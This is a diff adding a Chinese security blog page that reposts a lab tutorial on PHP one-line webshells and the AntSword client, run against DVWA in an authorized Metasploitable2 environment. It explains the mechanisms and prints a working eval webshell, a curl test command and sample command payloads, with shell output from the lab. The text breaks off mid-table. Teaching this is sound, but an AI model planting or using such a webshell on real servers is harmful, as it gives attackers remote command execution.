@@ -1,0 +1,491 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载） | Acheron</title><meta name="author" content="Acheron"><meta name="copyright" content="Acheron"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="本文转载自同学 Moonrabbit_7 的博客，已获作者同意。原文：https:&#x2F;&#x2F;moonrabbit07.github.io&#x2F;2026&#x2F;12&#x2F;05&#x2F;webshell-antsword&#x2F;文中实操记录为作者本机靶场（宿主转发 8081 → 靶机 80），与本站容器环境（8080、无 &#x2F;dvwa 前缀）略有差异，复现时以自己环境为准。   授权声明：本文实验在本地虚拟化的 Metasp">
+<meta property="og:type" content="article">
+<meta property="og:title" content="一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）">
+<meta property="og:url" content="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/">
+<meta property="og:site_name" content="Acheron">
+<meta property="og:description" content="本文转载自同学 Moonrabbit_7 的博客，已获作者同意。原文：https:&#x2F;&#x2F;moonrabbit07.github.io&#x2F;2026&#x2F;12&#x2F;05&#x2F;webshell-antsword&#x2F;文中实操记录为作者本机靶场（宿主转发 8081 → 靶机 80），与本站容器环境（8080、无 &#x2F;dvwa 前缀）略有差异，复现时以自己环境为准。   授权声明：本文实验在本地虚拟化的 Metasp">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/img/og-cover.jpg">
+<meta property="article:published_time" content="2026-12-05T07:58:00.000Z">
+<meta property="article:modified_time" content="2026-12-06T07:59:37.206Z">
+<meta property="article:author" content="Acheron">
+<meta property="article:tag" content="Web安全">
+<meta property="article:tag" content="一句话木马">
+<meta property="article:tag" content="蚁剑">
+<meta property="article:tag" content="DVWA">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/img/og-cover.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）",
+  "url": "https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/",
+  "image": "https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/img/Acheron.jpg",
+  "datePublished": "2026-12-05T07:58:00.000Z",
+  "dateModified": "2026-12-06T07:59:37.206Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Acheron",
+      "url": "https://qwnozxjvbidzzmfu.github.io/cyber-security--blog"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/cyber-security--blog/img/favicon.ico"><link rel="canonical" href="https://qwnozxjvbidzzmfu.github.io/cyber-security--blog/2026/12/05/%E8%BD%AC%E8%BD%BD%EF%BC%9A%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC%E4%B8%8E%E8%9A%81%E5%89%91/"><link rel="preconnect"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/cyber-security--blog/css/index.css?v=20261206155937"><link rel="stylesheet" href="/cyber-security--blog/pluginsSrc/@fortawesome/fontawesome-free/css/all.min.css?v=7.3.1"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/cyber-security--blog/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: '/cyber-security--blog/pluginsSrc/@egjs/infinitegrid/dist/infinitegrid.min.js?v=4.13.0',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>#web_bg{background-color:#e9eef5;}#page-header{background-color:transparent;}#footer{display:none!important;}.post-copyright__type{display:none;}</style><style>#page-header.nav-fixed #nav{display:none!important;}#page-header.not-top-img #nav{background:rgba(255,255,255,.55)!important;box-shadow:none!important;backdrop-filter:blur(4px);-webkit-backdrop-filter:blur(4px);}#nav #blog-info{display:none!important;}:root{--card-bg:rgba(255,255,255,.7);}[data-theme='dark']{--card-bg:rgba(18,18,18,.6);}</style><style>
+#nav #menus{margin-left:auto;display:flex;align-items:center;}
+#nav:not(.hide-menu) #menus .menus_items{display:flex;align-items:center;gap:8px;}
+#nav #menus .menus_item{padding:0;}
+#nav #menus .menus_item > a.site-page{display:inline-flex;align-items:center;gap:.4em;padding:6px 13px;border-radius:999px;background:rgba(15,23,42,.28);border:1px solid rgba(255,255,255,.28);color:#fff!important;font-size:.78em;font-weight:500;line-height:1.2;text-shadow:none;backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px);transition:background .25s ease,transform .25s ease;}
+#nav #menus .menus_item > a.site-page:hover{background:rgba(15,23,42,.5);color:#fff!important;transform:translateY(-1px);}
+#nav #menus .menus_item > a.site-page::after{display:none!important;}
+</style>
+<style>
+/* 404 是全站唯一没有顶部头图的页面（not-top-img），默认会给导航条加半透明白底，
+   在深色站点背景上像一条白边；这里让导航栏和其它页面一样透明 */
+.type-404 #page-header.not-top-img #nav{background:transparent!important;backdrop-filter:none!important;-webkit-backdrop-filter:none!important;box-shadow:none!important;}
+.type-404 #content-inner{min-height:calc(100vh - 70px);justify-content:center;}
+.type-404 #page{margin:0!important;}
+.type-404 .error-content{height:auto!important;margin:24px auto!important;width:100%!important;max-width:900px;}
+.type-404 .error-content .error-img{display:block;width:100%!important;height:auto!important;}
+.type-404 .error-content .error-img img{display:block;width:100%!important;height:auto!important;object-fit:initial!important;transform:none!important;transition:none!important;}
+.type-404 .error-content .error-info{display:none!important;}
+</style>
+<style>
+#article-container figure.highlight .highlight-tools{position:relative;}
+#article-container figure.highlight .highlight-tools .code-lang{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);flex:none;margin:0;padding:0;max-width:38%;font-weight:400;font-size:12px;letter-spacing:1px;opacity:.5;pointer-events:none;}
+#article-container figure.highlight .highlight-tools .copy-button{margin-left:auto;}
+</style>
+<meta name="generator" content="Hexo 7.3.0"><link rel="stylesheet" href="/cyber-security--blog/%E6%A0%B7%E5%BC%8F/%E6%8A%98%E5%8F%A0%E6%A0%87%E9%A2%98.css">
+<link rel="stylesheet" href="/cyber-security--blog/%E6%A0%B7%E5%BC%8F/obsidian.css">
+</head><body><div class="bg-animation" id="web_bg" style="background-image: url(/cyber-security--blog/img/image1.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/cyber-security--blog/img/Acheron.jpg" onerror="this.onerror=null;this.src='/cyber-security--blog/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="site-data text-center"><a href="/cyber-security--blog/%E5%BD%92%E6%A1%A3/"><div class="headline">文章</div><div class="length-num">11</div></a><a href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/"><div class="headline">标签</div><div class="length-num">18</div></a><a href="/cyber-security--blog/%E5%88%86%E7%B1%BB/"><div class="headline">分类</div><div class="length-num">3</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E5%88%86%E7%B1%BB/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E5%BD%92%E6%A1%A3/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/"><i class="fa-fw fas fa-home"></i><span> 返回首页</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/cyber-security--blog/"><span class="site-name">Acheron</span></a><a class="nav-page-title" href="/cyber-security--blog/"><span class="site-name">一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E5%88%86%E7%B1%BB/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E5%BD%92%E6%A1%A3/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/%E6%A0%87%E7%AD%BE/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/cyber-security--blog/"><i class="fa-fw fas fa-home"></i><span> 返回首页</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">一句话木马与蚁剑：一个文件为什么能控制一台服务器（转载）</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-05T07:58:00.000Z" title="发表于 2026-12-05 15:58:00">2026-12-05</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-06T07:59:37.206Z" title="更新于 2026-12-06 15:59:37">2026-12-06</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/cyber-security--blog/%E5%88%86%E7%B1%BB/%E8%BD%AC%E8%BD%BD/">转载</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><blockquote>
+<p>本文转载自同学 Moonrabbit_7 的博客，已获作者同意。原文：<a target="_blank" rel="noopener" href="https://moonrabbit07.github.io/2026/12/05/webshell-antsword/">https://moonrabbit07.github.io/2026/12/05/webshell-antsword/</a><br>文中实操记录为作者本机靶场（宿主转发 8081 → 靶机 80），与本站容器环境（8080、无 &#x2F;dvwa 前缀）略有差异，复现时以自己环境为准。</p>
+</blockquote>
+<blockquote>
+<p><strong>授权声明</strong>：本文实验在本地虚拟化的 Metasploitable2（DVWA）靶机内完成，属课程授权环境。文中地址、口令均为实验网段的临时配置，不代表任何真实系统。</p>
+</blockquote>
+<h2 id="一、先问一个问题"><a href="#一、先问一个问题" class="headerlink" title="一、先问一个问题"></a>一、先问一个问题</h2><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> @<span class="keyword">eval</span>(<span class="variable">$_POST</span>[<span class="string">&quot;a&quot;</span>]); <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>这么一个十来行的文件，为什么能让人浏览服务器目录、执行系统命令、甚至下载整站源码？</p>
+<p>如果只回答”因为 <code>eval</code> 会把字符串当代码执行”，那只是<strong>语法层</strong>的答案——知道 <code>eval</code> 干什么，不等于知道<strong>为什么这个文件会被执行、以谁的身份执行、能碰到什么</strong>。</p>
+<p>这篇文章按机制层重讲一遍：<strong>服务器的执行模型 → 数据与代码的边界 → 进程的权限边界</strong>。</p>
+<h2 id="二、前置：一次请求在服务端走了哪条路"><a href="#二、前置：一次请求在服务端走了哪条路" class="headerlink" title="二、前置：一次请求在服务端走了哪条路"></a>二、前置：一次请求在服务端走了哪条路</h2><p>浏览器发出 <code>GET /dvwa/hackable/uploads/shell.php</code>，服务端大致经历：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">TCP 连接 → HTTP 解析 → URL 路径映射到 DocumentRoot → 文件系统定位</span><br><span class="line">                                                          │</span><br><span class="line">                                    按扩展名分派 ─────────┤</span><br><span class="line">                                    │                     │</span><br><span class="line">                              .jpg/.css/.html        .php/.py/.jsp</span><br><span class="line">                              原样返回字节流          交给解释器执行</span><br><span class="line">                              （静态资源）            （动态资源）</span><br></pre></td></tr></table></figure>
+
+<p>关键在最后一步：**服务器不是”读文件返回”，而是”按后缀决定谁来处理”**。<code>.php</code> 被交给 PHP 解释器（Apache 的 mod_php 或 php-fpm），解释器执行完，把输出当作 HTTP 响应体返回。</p>
+<p>于是得到一个很重要的推论：</p>
+<blockquote>
+<p><strong>把一个 <code>.php</code> 文件放进”可执行目录”，等于在服务器上部署了一个程序。</strong><br>上传 <code>.jpg</code> 是传数据，上传 <code>.php</code> 是传<strong>可执行体</strong>。</p>
+</blockquote>
+<p>这也解释了为什么”文件上传漏洞”能升级成远程代码执行（RCE）——不是文件危险，是<strong>分派规则把文件当成了程序</strong>。</p>
+<h2 id="三、核心：eval-打破了”数据-代码”的边界"><a href="#三、核心：eval-打破了”数据-代码”的边界" class="headerlink" title="三、核心：eval 打破了”数据 &#x2F; 代码”的边界"></a>三、核心：eval 打破了”数据 &#x2F; 代码”的边界</h2><p>正常程序里，用户输入只走<strong>数据通道</strong>：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$id</span> = <span class="variable">$_GET</span>[<span class="string">&#x27;id&#x27;</span>];</span><br><span class="line"><span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(<span class="string">&quot;SELECT * FROM article WHERE id = ?&quot;</span>);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="variable">$id</span>]);          <span class="comment">// 输入永远是数据，不会被当成 SQL 语法</span></span><br></pre></td></tr></table></figure>
+
+<p>而一句话木马把输入接进了<strong>代码通道</strong>：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">HTTP body ──▶ $_POST[&quot;a&quot;] ──▶ eval() ──▶ 词法分析 → 语法树 → 执行</span><br><span class="line">                  ▲</span><br><span class="line">            本来是数据，被提升成了代码</span><br></pre></td></tr></table></figure>
+
+<p>逐段看这行代码：</p>
+<table>
+<thead>
+<tr>
+<th>片段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>$_POST[&quot;a&quot;]</code></td>
+<td>取 POST 请求里名为 <code>a</code> 的参数——<strong>这个参数名，就是蚁剑要填的”连接密码”</strong></td>
+</tr>
+<tr>
+<td><code>eval(...)</code></td>
+<td>把参数内容当作 PHP 代码执行</td>
+</tr>
+<tr>
+<td><code>@</code></td>
+<td>抑制报错，避免错误信息暴露路径与配置</td>
+</tr>
+<tr>
+<td><code>&lt;?php ... ?&gt;</code></td>
+<td>PHP 代码块标记，告诉解释器”这段要执行”</td>
+</tr>
+</tbody></table>
+<p>所以它的本质不是”一段病毒代码”，而是：</p>
+<blockquote>
+<p><strong>把”执行哪段代码”的决定权，从开发者手里转移给了 HTTP 请求方。</strong></p>
+</blockquote>
+<p>同类原语还有 <code>assert()</code>、<code>include()</code>、<code>call_user_func()</code>——它们本身不是漏洞，<strong>一旦参数来自外部输入，就等于把解释器入口开放给了请求方</strong>。</p>
+<h2 id="四、木马成立的三个条件"><a href="#四、木马成立的三个条件" class="headerlink" title="四、木马成立的三个条件"></a>四、木马成立的三个条件</h2><table>
+<thead>
+<tr>
+<th>条件</th>
+<th>含义</th>
+<th>DVWA 里为什么满足</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>能写文件</strong></td>
+<td>上传漏洞、文件包含、后台编辑器、备份恢复</td>
+<td>File Upload 模块允许上传 <code>.php</code></td>
+</tr>
+<tr>
+<td><strong>目录可访问</strong></td>
+<td>文件在 Web 根下，能通过 URL 请求到</td>
+<td>存在 <code>hackable/uploads/</code> 且可直接访问</td>
+</tr>
+<tr>
+<td><strong>服务器解析 PHP</strong></td>
+<td><code>.php</code> 被解释执行，而不是当文本下载</td>
+<td>Apache 配置了 PHP 处理器，目录未禁用执行</td>
+</tr>
+</tbody></table>
+<p>三条同时成立，才是”能控制”；缺任何一条，你拿到的只是一个躺在磁盘上的文本文件。</p>
+<h2 id="五、执行身份：www-data-是从哪来的"><a href="#五、执行身份：www-data-是从哪来的" class="headerlink" title="五、执行身份：www-data 是从哪来的"></a>五、执行身份：www-data 是从哪来的</h2><p>很多教程直接说”你的马以 <code>www-data</code> 运行”，但没解释为什么。这里有个设计上的矛盾：</p>
+<ul>
+<li><strong>绑定 80 端口</strong>需要 root（1024 以下属特权端口）</li>
+<li><strong>处理 HTTP 请求</strong>完全不需要 root</li>
+</ul>
+<p>所以 Apache 拆成两段：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">root 启动 master（只为 bind :80）</span><br><span class="line">      │</span><br><span class="line">      ├─ fork 工作进程 → setuid(33) → 降权为 www-data</span><br><span class="line">      │</span><br><span class="line">      └─ 之后所有请求都由 www-data 的进程处理</span><br></pre></td></tr></table></figure>
+
+<p>在靶机上可以直接验证：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">$ ps aux | grep apache2</span><br><span class="line">root      4621  /usr/sbin/apache2 -k start     ← master，root</span><br><span class="line">www-data  5076  /usr/sbin/apache2 -k start     ← worker，www-data</span><br><span class="line">www-data  5078  /usr/sbin/apache2 -k start</span><br><span class="line"></span><br><span class="line">$ getent passwd www-data</span><br><span class="line">www-data:x:33:33:www-data:/var/www:/bin/sh</span><br></pre></td></tr></table></figure>
+
+<p>这就是<strong>特权分离（privilege separation）</strong>：启动需要特权，干活不需要，那就坚决不给。PHP 作为 Apache 模块跑在 worker 里，所以你的木马天然继承 <code>www-data</code> 的身份。</p>
+<p><strong>这直接决定了木马的能力边界：</strong></p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">可读：/var/www/dvwa（属主就是 www-data）</span><br><span class="line">不可读：/root/flag.txt（700 root:root）</span><br></pre></td></tr></table></figure>
+
+<p>所以 WebShell 给的是”立足点”，不是”最高权限”。想读 <code>/root</code> 下的东西，就要进入下一步：<strong>提权</strong>。</p>
+<h2 id="六、蚁剑不是远控，它是”PHP-代码生成器”"><a href="#六、蚁剑不是远控，它是”PHP-代码生成器”" class="headerlink" title="六、蚁剑不是远控，它是”PHP 代码生成器”"></a>六、蚁剑不是远控，它是”PHP 代码生成器”</h2><p>很多人以为蚁剑像木马一样建立长连接。不是的——<strong>它的每一次操作都是一次独立的 HTTP POST</strong>：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/dvwa/hackable/uploads/shell.php</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line"><span class="language-ini"><span class="attr">a</span>=system(<span class="string">&#x27;id&#x27;</span>)<span class="comment">;</span></span></span><br></pre></td></tr></table></figure>
+
+<p>服务端执行后把结果 echo 回来，客户端把文本渲染成界面。所以：</p>
+<table>
+<thead>
+<tr>
+<th>蚁剑里的功能</th>
+<th>实际发过去的 PHP</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>文件管理（列目录）</td>
+<td><code>scandir(&#39;/var/www/dvwa&#39;)</code></td>
+</tr>
+<tr>
+<td>读文件</td>
+<td><code>file_get_contents(&#39;config.php&#39;)</code></td>
+</tr>
+<tr>
+<td>写 &#x2F; 删文件</td>
+<td><code>file_put_contents()</code> &#x2F; <code>unlink()</code></td>
+</tr>
+<tr>
+<td>虚拟终端</td>
+<td><code>system(&#39;id&#39;)</code> &#x2F; <code>shell_exec()</code></td>
+</tr>
+<tr>
+<td>数据库管理</td>
+<td><code>new mysqli(...)</code></td>
+</tr>
+</tbody></table>
+<p>所谓”添加数据”要填的三样东西，本质是回答三个问题：</p>
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>回答的问题</th>
+<th>值从哪来</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>URL</td>
+<td>往哪发</td>
+<td>上传成功后的完整路径</td>
+</tr>
+<tr>
+<td>连接密码</td>
+<td>参数叫什么</td>
+<td>木马里的 <code>$_POST[&quot;xxx&quot;]</code></td>
+</tr>
+<tr>
+<td>编码器</td>
+<td>内容怎么编</td>
+<td>木马怎么解码（裸 <code>eval</code> → default）</td>
+</tr>
+</tbody></table>
+<p><strong>三者必须和木马严格对应</strong>，这是新手最容易错的地方：密码填错、编码器选错，现象都一样——“连接失败”。</p>
+<h2 id="七、实操记录（本机靶场）"><a href="#七、实操记录（本机靶场）" class="headerlink" title="七、实操记录（本机靶场）"></a>七、实操记录（本机靶场）</h2><p><strong>环境</strong>：Metasploitable2 的 DVWA，宿主转发 <code>8081 → 靶机 80</code>，浏览器与蚁剑都在宿主上。</p>
+<h3 id="1-写马"><a href="#1-写马" class="headerlink" title="1. 写马"></a>1. 写马</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> @<span class="keyword">eval</span>(<span class="variable">$_POST</span>[<span class="string">&quot;a&quot;</span>]); <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="/cyber-security--blog/%E5%9B%BE%E7%89%87/%E8%BD%AC%E8%BD%BD%E8%9A%81%E5%89%91-shell-code.png" alt="编辑木马" loading='lazy'></p>
+<h3 id="2-上传并验证"><a href="#2-上传并验证" class="headerlink" title="2. 上传并验证"></a>2. 上传并验证</h3><p>DVWA → File Upload → 上传后页面提示：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">../../hackable/uploads/shell.php</span><br><span class="line">succesfully uploaded!</span><br></pre></td></tr></table></figure>
+
+<p><strong>先验证，再开客户端</strong>（能省掉 80% 的瞎试）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">curl -s -d <span class="string">&quot;a=echo &#x27;OK-&#x27;.(8*8);&quot;</span> \</span><br><span class="line">  http://127.0.0.1:8081/dvwa/hackable/uploads/shell.php</span><br><span class="line"><span class="comment"># OK-64</span></span><br></pre></td></tr></table></figure>
+
+<p>返回 <code>OK-64</code> 说明：文件在、路径对、参数名对、PHP 在正常执行。</p>
+<h3 id="3-蚁剑连接"><a href="#3-蚁剑连接" class="headerlink" title="3. 蚁剑连接"></a>3. 蚁剑连接</h3><p><img src="/cyber-security--blog/%E5%9B%BE%E7%89%87/%E8%BD%AC%E8%BD%BD%E8%9A%81%E5%89%91-add-data.png" alt="添加数据" loading='lazy'></p>
+<p>URL、密码（<code>a</code>）、编码器（default）三栏与木马对应，测试连接通过。</p>
+<h3 id="4-虚拟终端验证身份"><a href="#4-虚拟终端验证身份" class="headerlink" title="4. 虚拟终端验证身份"></a>4. 虚拟终端验证身份</h3><p><img src="/cyber-security--blog/%E5%9B%BE%E7%89%87/%E8%BD%AC%E8%BD%BD%E8%9A%81%E5%89%91-terminal.png" alt="虚拟终端" loading='lazy'></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">id</span></span><br><span class="line">uid=33(www-data) gid=33(www-data) <span class="built_in">groups</span>=33(www-data)</span><br><span class="line"></span><br><span class="line">$ <span class="built_in">uname</span> -a</span><br><span class="line">Linux metasploitable 2.6.24-16-server <span class="comment">#1 SMP i686 GNU/Linux</span></span><br><span class="line"></span><br><span class="line">$ <span class="built_in">ls</span> /var/www</span><br><span class="line">dav  dvwa  index.php  mutillidae  phpMyAdmin  phpinfo.php  tikiwiki ...</span><br></pre></td></tr></table></figure>
+
+<p>到这一步，”控制网站”已经是事实：能读目录、能执行命令、能以 Web 服务账号操作服务器。</p>
+<h2 id="八、连不上时怎么排查"><a href="#八、连不上时怎么排查" class="headerlink" title="八、连不上时怎么排查"></a>八、连不上时怎么排查</h2><table>
+<thead>
+<tr>
+<th>现象</th>
+<th>原因</th>
+<th>处理</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>蚁剑报”连接失败”，返回空白</td>
+<td>参数名不匹配</td>
+<td>密码必须等于 <code>$_POST[&quot;...&quot;]</code> 里的名字</td>
+</tr>
+<tr>
+<td>返回一堆乱码&#x2F;报错</td>
+<td>编码器与木马解码方式不符</td>
+<td>裸 <code>eval</code> 选 default；<code>base64_decode</code> 选 base64</td>
+</tr>
